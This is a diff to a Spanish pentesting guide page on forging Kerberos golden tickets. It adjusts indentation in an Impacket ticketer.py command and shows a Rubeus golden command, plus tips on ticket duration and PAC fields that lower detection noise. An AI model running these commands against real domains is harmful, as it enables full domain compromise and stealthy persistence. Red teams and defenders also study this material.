@@ -46,8 +46,8 @@ Rubeus.exe golden /aes256:<krbtgt_aes256> /user:<username> /ldap /printcmd /nowr
 Desde Linux, las versiones recientes de Impacket también permiten añadir las estructuras PAC más recientes y establecer un periodo de validez realista:
 ```bash
 python3 ticketer.py -aesKey <krbtgt_aes256> -domain-sid <DOMAIN_SID> -domain <DOMAIN> \
--user-id 500 -groups 512,513,518,519 -duration 10 \
--extra-pac administrator
+  -user-id 500 -groups 512,513,518,519 -duration 10 \
+  -extra-pac administrator
 ```
 - `-duration` está expresado en **horas**. El valor predeterminado es de **10 años**, lo que genera mucho ruido.
 - `-extra-pac` añade la información `UPN_DNS` más reciente del PAC.
